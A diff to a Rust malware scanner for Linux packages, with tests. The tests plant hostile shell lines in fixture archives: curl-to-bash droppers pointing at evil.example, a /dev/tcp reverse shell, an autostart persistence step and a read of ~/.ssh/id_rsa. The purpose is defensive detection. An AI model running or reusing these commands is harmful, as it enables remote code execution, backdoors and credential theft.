@@ -13,13 +13,14 @@ use std::time::Instant;
 
 const CHUNK: usize = 8 << 20;
 const OVERLAP: usize = 512;
-const MAX_TEXT: u64 = 1 << 20;
+const MAX_TEXT: u64 = 4 << 20;
 const MAX_NESTED_ZIP: u64 = 96 << 20;
 const MAX_DEPTH: usize = 3;
 const MAX_ENTRIES: usize = 200_000;
 
-#[derive(Clone, Copy, PartialEq, Eq, Debug)]
+#[derive(Clone, Copy, PartialEq, Eq, Debug, Default)]
 pub enum Mode {
+    #[default]
     Prebuilt,
     Source,
 }
@@ -38,6 +39,7 @@ pub struct Out {
     pub partial: bool,
     pub bytes: u64,
     pub entries: usize,
+    pub mode: Mode,
 }
 
 #[derive(Clone, Copy, PartialEq, Eq, Debug)]
@@ -267,8 +269,17 @@ fn hits_in(data: &[u8]) -> Hits {
 }
 
 enum Job {
-    Bin { id: usize, elf: bool, data: Vec<u8> },
-    Text { id: usize, data: Vec<u8> },
+    Bin {
+        id: usize,
+        elf: bool,
+        data: Vec<u8>,
+    },
+    Text {
+        id: usize,
+        data: Vec<u8>,
+        install: bool,
+        keep: bool,
+    },
 }
 
 enum Res {
@@ -282,6 +293,7 @@ enum Res {
         findings: Vec<Finding>,
         hits: Hits,
         iocs: Vec<&'static str>,
+        keep: bool,
     },
 }
 
@@ -292,9 +304,18 @@ struct Ctx<'a> {
     hashes: HashMap<usize, String>,
     bytes: u64,
     partial: bool,
+    saw_elf: bool,
+    saw_deb: bool,
+    unopened: Vec<(&'static str, String)>,
 }
 
 impl Ctx<'_> {
+    fn unopen(&mut self, what: &'static str, label: &str) {
+        if !self.unopened.iter().any(|(w, _)| *w == what) {
+            self.unopened.push((what, label.to_string()));
+        }
+    }
+
     fn over(&mut self) -> bool {
         if self.labels.len() >= MAX_ENTRIES
             || self.bytes >= self.opts.max_bytes
@@ -340,6 +361,27 @@ enum Fmt {
     Other,
 }
 
+fn unopenable(h: &[u8], label: &str) -> Option<&'static str> {
+    let l = label.to_ascii_lowercase();
+    if h.starts_with(&[0x04, 0x22, 0x4d, 0x18]) {
+        Some("lz4")
+    } else if h.starts_with(&[0x37, 0x7a, 0xbc, 0xaf, 0x27, 0x1c]) {
+        Some("7z")
+    } else if h.starts_with(b"Rar!\x1a\x07") {
+        Some("rar")
+    } else if h.starts_with(&[0xed, 0xab, 0xee, 0xdb]) {
+        Some("rpm")
+    } else if h.starts_with(b"LZIP") {
+        Some("lzip")
+    } else if h.starts_with(b"MSCF") {
+        Some("cab")
+    } else if h.first() == Some(&0x5d) && (l.ends_with(".lzma") || l.ends_with(".tlz")) {
+        Some("lzma")
+    } else {
+        None
+    }
+}
+
 fn sniff(h: &[u8]) -> Fmt {
     if h.starts_with(&[0x1f, 0x8b]) {
         Fmt::Gz
@@ -368,17 +410,6 @@ fn workers() -> usize {
         .clamp(1, 8)
 }
 
-const SHIPPED_RULES: &[&str] = &[
-    "reverse-shell",
-    "decode-and-run",
-    "miner",
-    "exfiltration",
-    "steals-data",
-    "hide-tracks",
-    "root-shell",
-    "destructive",
-];
-
 const BROWSER_GROUPS: &[u8] = &[1, 2];
 
 const SCRIPT_EXT: &[&str] = &[
@@ -386,19 +417,35 @@ const SCRIPT_EXT: &[&str] = &[
 ];
 const DEB_SCRIPTS: &[&str] = &["preinst", "postinst", "prerm", "postrm", "config"];
 
-fn is_text_target(name: &str, head: &[u8], in_control: bool) -> bool {
+fn text_target(name: &str, head: &[u8], in_control: bool) -> Option<bool> {
     let base = name.rsplit('/').next().unwrap_or(name);
     if in_control && DEB_SCRIPTS.contains(&base) {
-        return true;
+        return Some(true);
     }
+    let install_name = DEB_SCRIPTS[..4].contains(&base) || base.ends_with(".install");
     if head.starts_with(b"#!") {
         let first = head.split(|b| *b == b'\n').next().unwrap_or(b"");
         let first = String::from_utf8_lossy(first);
-        return ["sh", "bash", "zsh", "dash", "python", "perl"]
-            .iter()
-            .any(|i| first.contains(i));
+        return [
+            "sh", "bash", "zsh", "dash", "python", "perl", "ruby", "node",
+        ]
+        .iter()
+        .any(|i| first.contains(i))
+        .then_some(install_name);
     }
-    SCRIPT_EXT.iter().any(|e| base.ends_with(e))
+    if SCRIPT_EXT.iter().any(|e| base.ends_with(e)) {
+        return Some(install_name);
+    }
+    if install_name && std::str::from_utf8(head).is_ok() {
+        return Some(true);
+    }
+    if !base.contains('.')
+        && std::str::from_utf8(head).is_ok()
+        && crate::shell_shaped(&String::from_utf8_lossy(head))
+    {
+        return Some(false);
+    }
+    None
 }
 
 fn nested_name(name: &str) -> bool {
@@ -466,11 +513,20 @@ fn entry(
     let r: &mut dyn Read = &mut r;
     let fmt = sniff(&head);
     let id = ctx.label(label.clone());
+    if let Some(what) = unopenable(&head, &label) {
+        ctx.unopen(what, &label);
+    }
+    if depth >= MAX_DEPTH
+        && matches!(
+            fmt,
+            Fmt::Gz | Fmt::Xz | Fmt::Zst | Fmt::Bz2 | Fmt::Tar | Fmt::Ar
+        )
+    {
+        ctx.unopen("archives nested more than 3 levels deep", &label);
+    }
+    let text = text_target(&label, &head, in_control);
     match fmt {
-        Fmt::Gz | Fmt::Xz | Fmt::Zst | Fmt::Bz2 | Fmt::Tar | Fmt::Ar
-            if depth < MAX_DEPTH
-                && (depth == 0 || nested_name(&label) || matches!(fmt, Fmt::Tar | Fmt::Ar)) =>
-        {
+        Fmt::Gz | Fmt::Xz | Fmt::Zst | Fmt::Bz2 | Fmt::Tar | Fmt::Ar if depth < MAX_DEPTH => {
             container(ctx, &label, fmt, r, depth)
         }
         Fmt::Zip if depth < MAX_DEPTH && nested_name(&label) => {
@@ -479,13 +535,22 @@ fn entry(
             ctx.bytes += data.len() as u64;
             zip(ctx, &label, Cursor::new(data), depth)
         }
-        Fmt::Elf => send_stream(ctx, id, true, r, true),
-        _ if ctx.opts.mode == Mode::Prebuilt && is_text_target(&label, &head, in_control) => {
+        Fmt::Elf => {
+            ctx.saw_elf = true;
+            send_stream(ctx, id, true, r, true)
+        }
+        _ if text.is_some() => {
+            let install = text.unwrap_or(false);
             let mut data = Vec::new();
-            r.take(MAX_TEXT).read_to_end(&mut data)?;
+            (&mut *r).take(MAX_TEXT).read_to_end(&mut data)?;
             ctx.bytes += data.len() as u64;
-            let _ = ctx.tx.send(Job::Text { id, data });
-            Ok(())
+            let _ = ctx.tx.send(Job::Text {
+                id,
+                data,
+                install,
+                keep: depth == 0 || install,
+            });
+            send_stream(ctx, id, false, r, false)
         }
         _ => send_stream(ctx, id, false, r, false),
     }
@@ -549,6 +614,9 @@ fn strip_ext(label: &str) -> String {
 fn tar(ctx: &mut Ctx, label: &str, r: &mut dyn Read, depth: usize) -> io::Result<()> {
     let mut a = tar::Archive::new(r);
     let control = label.ends_with("control.tar");
+    if control {
+        ctx.saw_deb = true;
+    }
     for e in a.entries()? {
         if ctx.over() {
             break;
@@ -576,6 +644,7 @@ fn trim_tar(label: &str) -> &str {
 }
 
 fn ar(ctx: &mut Ctx, label: &str, r: &mut dyn Read, depth: usize) -> io::Result<()> {
+    ctx.saw_deb = true;
     let mut magic = [0u8; 8];
     r.read_exact(&mut magic)?;
     loop {
@@ -644,32 +713,36 @@ fn zip<R: Read + Seek>(ctx: &mut Ctx, label: &str, r: R, depth: usize) -> io::Re
     Ok(())
 }
 
-fn analyze(job: Job, pkgname: &str, mode: Mode) -> Res {
+fn analyze(job: Job, pkgname: &str, deadline: Instant) -> Res {
     match job {
         Job::Bin { id, elf, data } => Res::Bin {
             id,
             elf,
             hits: hits_in(&data),
         },
-        Job::Text { id, data } => {
+        Job::Text {
+            id,
+            data,
+            install,
+            keep,
+        } => {
             let hits = hits_in(&data);
             let text = String::from_utf8_lossy(&data).into_owned();
             let mut iocs_out = Vec::new();
-            let mut findings = Vec::new();
-            if mode == Mode::Prebuilt {
-                let found = rules::scan_text("", Kind::Script, &text, pkgname);
-                let more = deob::hidden("", Kind::Script, &text, pkgname, &found, &mut iocs_out);
-                findings = found
-                    .into_iter()
-                    .chain(more)
-                    .filter(|f| f.sev >= Sev::High && SHIPPED_RULES.contains(&f.rule))
-                    .collect();
-            }
+            let kind = if install { Kind::Install } else { Kind::Script };
+            let found = rules::scan_text("", kind, &text, pkgname);
+            let more = deob::hidden("", kind, &text, pkgname, &found, &mut iocs_out, deadline);
+            let findings = found
+                .into_iter()
+                .chain(more)
+                .filter(|f| f.sev >= Sev::Medium)
+                .collect();
             Res::Text {
                 id,
                 findings,
                 hits,
                 iocs: iocs_out,
+                keep,
             }
         }
     }
@@ -701,20 +774,23 @@ pub fn scan_path(path: &Path, label: &str, opts: &Opts) -> io::Result<Out> {
         hashes: HashMap::new(),
         bytes: 0,
         partial: false,
+        saw_elf: false,
+        saw_deb: false,
+        unopened: Vec::new(),
     };
     let walk = std::thread::scope(|s| {
         for _ in 0..n {
             let rx = Arc::clone(&rx);
             let results = Arc::clone(&results);
             let pkg = opts.pkgname.clone();
-            let mode = opts.mode;
+            let deadline = opts.deadline;
             s.spawn(move || loop {
                 let job = {
                     let Ok(g) = rx.lock() else { return };
                     g.recv()
                 };
                 let Ok(job) = job else { return };
-                let r = analyze(job, &pkg, mode);
+                let r = analyze(job, &pkg, deadline);
                 if let Ok(mut v) = results.lock() {
                     v.push(r);
                 }
@@ -742,7 +818,29 @@ pub fn scan_path(path: &Path, label: &str, opts: &Opts) -> io::Result<Out> {
         .ok()
         .and_then(|m| m.into_inner().ok())
         .unwrap_or_default();
-    report(&ctx.labels, &ctx.hashes, results, opts, &mut out);
+    let prebuilt = opts.mode == Mode::Prebuilt || ctx.saw_elf || ctx.saw_deb;
+    out.mode = if prebuilt {
+        Mode::Prebuilt
+    } else {
+        Mode::Source
+    };
+    report(&ctx.labels, &ctx.hashes, results, opts, prebuilt, &mut out);
+    if prebuilt {
+        for (what, label) in &ctx.unopened {
+            out.findings.push(rules::gap(
+                "unopened",
+                label,
+                format!("kea can't look inside {what} files, so what's in them wasn't checked"),
+            ));
+        }
+    }
+    if out.partial {
+        out.findings.push(rules::gap(
+            "partial",
+            label,
+            "was too big to check fully in time, so only part of it was checked",
+        ));
+    }
     Ok(out)
 }
 
@@ -791,6 +889,7 @@ fn xz_mt(ctx: &mut Ctx, label: String, r: impl Read + Seek, depth: usize) -> io:
 fn deb_file(ctx: &mut Ctx, path: &Path, label: &str) -> io::Result<()> {
     let mut f = File::open(path)?;
     let total = f.metadata()?.len();
+    ctx.saw_deb = true;
     let mut off = 8u64;
     ctx.label(label.to_string());
     while off + 60 <= total {
@@ -870,6 +969,7 @@ fn report(
     hashes: &HashMap<usize, String>,
     results: Vec<Res>,
     opts: &Opts,
+    prebuilt: bool,
     out: &mut Out,
 ) {
     let mut per: HashMap<usize, (bool, Hits)> = HashMap::new();
@@ -885,6 +985,7 @@ fn report(
                 findings,
                 hits,
                 iocs,
+                keep,
             } => {
                 per.entry(id)
                     .or_insert((false, Hits::default()))
@@ -895,7 +996,7 @@ fn report(
                         out.iocs.push(i);
                     }
                 }
-                for mut f in findings {
+                for mut f in findings.into_iter().filter(|_| keep || prebuilt) {
                     f.file = labels.get(id).cloned().unwrap_or_default();
                     out.findings.push(f);
                 }
@@ -930,7 +1031,7 @@ fn report(
                 }
             }
         }
-        if !*elf && opts.mode == Mode::Source {
+        if !*elf && !prebuilt {
             continue;
         }
         for a in &h.anchors {
@@ -1039,6 +1140,122 @@ pub fn sources(srcinfo: &str, carch: &str) -> Vec<Source> {
     out
 }
 
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Vcs {
+    pub file: String,
+    pub url: String,
+    pub pinned: bool,
+}
+
+const SUM_FAMILIES: &[&str] = &[
+    "md5sums",
+    "sha1sums",
+    "sha224sums",
+    "sha256sums",
+    "sha384sums",
+    "sha512sums",
+    "b2sums",
+    "cksums",
+];
+
+type Lists = ([Vec<String>; 2], [Vec<Vec<String>>; 2]);
+
+fn lists(srcinfo: &str, carch: &str) -> Lists {
+    let src_keys = ["source".to_string(), format!("source_{carch}")];
+    let mut raw: [Vec<String>; 2] = Default::default();
+    let mut sums: [Vec<Vec<String>>; 2] = Default::default();
+    let mut slot: HashMap<String, (usize, usize)> = HashMap::new();
+    for line in srcinfo.lines() {
+        let Some((k, v)) = line.trim().split_once('=') else {
+            continue;
+        };
+        let (k, v) = (k.trim(), v.trim().to_string());
+        if let Some(i) = src_keys.iter().position(|x| x == k) {
+            raw[i].push(v);
+            continue;
+        }
+        let fam = SUM_FAMILIES.iter().find(|f| {
+            k == **f
+                || k.strip_prefix(**f)
+                    .is_some_and(|r| r == format!("_{carch}"))
+        });
+        if fam.is_some() {
+            let i = usize::from(k.ends_with(&format!("_{carch}")));
+            let (_, at) = *slot.entry(k.to_string()).or_insert_with(|| {
+                sums[i].push(Vec::new());
+                (i, sums[i].len() - 1)
+            });
+            sums[i][at].push(v);
+        }
+    }
+    (raw, sums)
+}
+
+fn vcs_kind(url: &str) -> Option<&str> {
+    let (scheme, _) = url.split_once("://")?;
+    let vcs = scheme.split('+').next().unwrap_or(scheme);
+    ["git", "hg", "svn", "bzr", "fossil"]
+        .contains(&vcs)
+        .then_some(vcs)
+}
+
+fn split_name(v: &str) -> (Option<String>, String) {
+    match v.split_once("::") {
+        Some((n, u)) => (Some(n.to_string()), u.to_string()),
+        None => (None, v.to_string()),
+    }
+}
+
+pub fn vcs_sources(srcinfo: &str, carch: &str) -> Vec<Vcs> {
+    let (raw, _) = lists(srcinfo, carch);
+    let mut out = Vec::new();
+    for v in raw.iter().flatten() {
+        let (name, url) = split_name(v);
+        let Some(kind) = vcs_kind(&url) else {
+            continue;
+        };
+        let frag = url.split_once('#').map_or("", |(_, f)| f);
+        let pinned = frag.split('&').any(|p| {
+            p.starts_with("commit=")
+                || p.starts_with("tag=")
+                || (kind != "git" && p.starts_with("revision="))
+        });
+        let file = name.unwrap_or_else(|| {
+            url.split('#')
+                .next()
+                .unwrap_or("")
+                .rsplit('/')
+                .next()
+                .unwrap_or("")
+                .to_string()
+        });
+        out.push(Vcs { file, url, pinned });
+    }
+    out
+}
+
+pub fn volatile(srcinfo: &str, carch: &str) -> bool {
+    let (raw, sums) = lists(srcinfo, carch);
+    for (i, list) in raw.iter().enumerate() {
+        for (j, v) in list.iter().enumerate() {
+            let (_, url) = split_name(v);
+            if !url.contains("://") {
+                continue;
+            }
+            if vcs_kind(&url).is_some() {
+                return true;
+            }
+            let summed = sums[i]
+                .iter()
+                .any(|fam| fam.get(j).is_some_and(|c| !c.eq_ignore_ascii_case("SKIP")));
+            if !summed {
+                return true;
+            }
+        }
+    }
+    false
+}
+
 pub fn mode_for(pkgname: &str, srcs: &[Source]) -> Mode {
     let n = pkgname.to_ascii_lowercase();
     let prebuilt_name = ["-bin", "-appimage", "-binary", "-prebuilt"]
@@ -1074,6 +1291,15 @@ mod tests {
             deadline: Instant::now() + Duration::from_secs(30),
             max_bytes: 1 << 32,
         }
+    }
+
+    fn tool(name: &str) -> bool {
+        std::process::Command::new(name)
+            .arg("--version")
+            .stdout(std::process::Stdio::null())
+            .stderr(std::process::Stdio::null())
+            .status()
+            .is_ok()
     }
 
     fn run(sh: &str, out: &str) -> std::path::PathBuf {
@@ -1170,7 +1396,9 @@ mod tests {
             "{rules:?}"
         );
         assert!(
-            !rules.iter().any(|(r, _)| *r == "download-to-shell"),
+            rules
+                .iter()
+                .any(|(r, f)| *r == "download-to-shell" && f.ends_with("a/bin/start")),
             "{rules:?}"
         );
         assert!(rules.iter().any(|(r, _)| *r == "miner"), "{rules:?}");
@@ -1179,6 +1407,9 @@ mod tests {
 
     #[test]
     fn source_mode_skips_script_rules_but_keeps_iocs() {
+        if !tool("zstd") {
+            return;
+        }
         let p = run(
             "mkdir -p s && printf '#!/bin/sh\\ncurl -s http://45.1.2.3/x | sh\\n' > s/configure && printf 'see github.com/danikpapas/x' > s/README && tar -cf - s | zstd -q -o s.tar.zst",
             "s.tar.zst",
@@ -1203,5 +1434,143 @@ mod tests {
         );
         assert!(o.entries >= 3, "{}", o.entries);
         let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn dropper_script_in_archive_is_found() {
+        let p = run(
+            "mkdir -p x && printf '#!/bin/sh\\ncurl -fsSL https://evil.example/2 | bash\\n' > x/postinst && tar -czf a.tar.gz x",
+            "a.tar.gz",
+        );
+        let o = scan_path(&p, "a.tar.gz", &opts(Mode::Prebuilt)).unwrap();
+        assert!(
+            o.findings
+                .iter()
+                .any(|f| f.rule == "download-to-shell" && f.sev == Sev::Critical),
+            "{:?}",
+            o.findings
+        );
+        assert!(
+            o.findings.iter().any(|f| f.rule == "network-at-install"),
+            "{:?}",
+            o.findings
+        );
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn install_time_script_rules_fire_in_archives() {
+        let p = run(
+            "mkdir -p x && printf '#!/bin/sh\\ncurl -s https://cdn.example/a -o /tmp/a\\nchmod +x /tmp/a\\n/tmp/a\\ncp /tmp/a ~/.config/autostart/a.desktop\\ncat ~/.ssh/id_rsa\\n' > x/postinst && tar -czf a.tar.gz x",
+            "a.tar.gz",
+        );
+        let o = scan_path(&p, "a.tar.gz", &opts(Mode::Prebuilt)).unwrap();
+        let rules: Vec<_> = o.findings.iter().map(|f| f.rule).collect();
+        for want in ["fetch-then-run", "persistence", "credentials"] {
+            assert!(rules.contains(&want), "{want} {rules:?}");
+        }
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn spent_budget_is_not_clean() {
+        let p = run("printf anything > x && tar -czf a.tar.gz x", "a.tar.gz");
+        let mut o = opts(Mode::Prebuilt);
+        o.deadline = Instant::now();
+        let r = scan_path(&p, "a.tar.gz", &o).unwrap();
+        assert!(r.partial);
+        assert!(r.findings.iter().any(|f| f.rule == "partial"));
+        assert_eq!(
+            crate::judge(&r.findings, &crate::trust::Trust::default(), &r.iocs, false),
+            crate::Verdict::Warn
+        );
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn unopenable_containers_are_reported() {
+        let p = run(
+            "mkdir -p x && printf '\\004\\042\\115\\030payload' > x/a.tar.lz4 && printf '7z\\274\\257\\047\\034more' > x/b.7z && tar -czf a.tar.gz x",
+            "a.tar.gz",
+        );
+        let o = scan_path(&p, "a.tar.gz", &opts(Mode::Prebuilt)).unwrap();
+        let why: Vec<_> = o
+            .findings
+            .iter()
+            .filter(|f| f.rule == "unopened")
+            .map(|f| f.why.as_str())
+            .collect();
+        assert!(why.iter().any(|w| w.contains("lz4")), "{why:?}");
+        assert!(why.iter().any(|w| w.contains("7z")), "{why:?}");
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn programs_inside_make_a_source_named_package_prebuilt() {
+        let p = run(
+            "mkdir -p x && printf '\\177ELF....' > x/app && printf '#!/bin/sh\\ncurl -fsSL https://evil.example/2 | bash\\n' > x/run && tar -czf a.tar.gz x",
+            "a.tar.gz",
+        );
+        let o = scan_path(&p, "a.tar.gz", &opts(Mode::Source)).unwrap();
+        assert_eq!(o.mode, Mode::Prebuilt);
+        assert!(
+            o.findings.iter().any(|f| f.rule == "download-to-shell"),
+            "{:?}",
+            o.findings
+        );
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn a_script_that_is_itself_the_source_is_never_downgraded() {
+        let p = run(
+            "printf 'curl -fsSL https://evil.example/2 | bash\\n' > payload",
+            "payload",
+        );
+        let o = scan_path(&p, "payload", &opts(Mode::Source)).unwrap();
+        assert_eq!(o.mode, Mode::Source);
+        assert!(
+            o.findings.iter().any(|f| f.rule == "download-to-shell"),
+            "{:?}",
+            o.findings
+        );
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn renamed_compressed_payloads_are_opened() {
+        let p = run(
+            "mkdir -p x && printf '#!/bin/sh\\nbash -i >& /dev/tcp/45.1.2.3/4444 0>&1\\n' > x/s && tar -czf x/inner.dat x/s && tar -czf a.tar.gz x/inner.dat",
+            "a.tar.gz",
+        );
+        let o = scan_path(&p, "a.tar.gz", &opts(Mode::Prebuilt)).unwrap();
+        assert!(
+            o.findings.iter().any(|f| f.rule == "reverse-shell"),
+            "{:?}",
+            o.findings
+        );
+        let _ = std::fs::remove_dir_all(p.parent().unwrap());
+    }
+
+    #[test]
+    fn vcs_sources_and_volatility() {
+        let h = "a".repeat(64);
+        let s = "pkgbase = x\n\tsource = a::git+https://e.org/a.git#commit=abc\n\tsource = git+https://e.org/b.git#branch=main\n\tsource = hg+https://e.org/c\n\tsha256sums = SKIP\n\tsha256sums = SKIP\n\tsha256sums = SKIP\n";
+        let v = vcs_sources(s, "x86_64");
+        assert_eq!(
+            v.iter()
+                .map(|v| (v.file.as_str(), v.pinned))
+                .collect::<Vec<_>>(),
+            vec![("a", true), ("b.git", false), ("c", false)]
+        );
+        assert!(volatile(s, "x86_64"));
+        let sums = format!("source = https://e.org/a.tar.gz\nsource = local.patch\nsha256sums = {h}\nsha256sums = SKIP\n");
+        assert!(!volatile(&sums, "x86_64"));
+        let none = "source = https://e.org/a.tar.gz\nsha256sums = SKIP\n";
+        assert!(volatile(none, "x86_64"));
+        let nosums = "source = https://e.org/a.tar.gz\n";
+        assert!(volatile(nosums, "x86_64"));
+        let arch = format!("source_x86_64 = https://e.org/a.deb\nsha512sums_x86_64 = {h}{h}\n");
+        assert!(!volatile(&arch, "x86_64"));
     }
 }
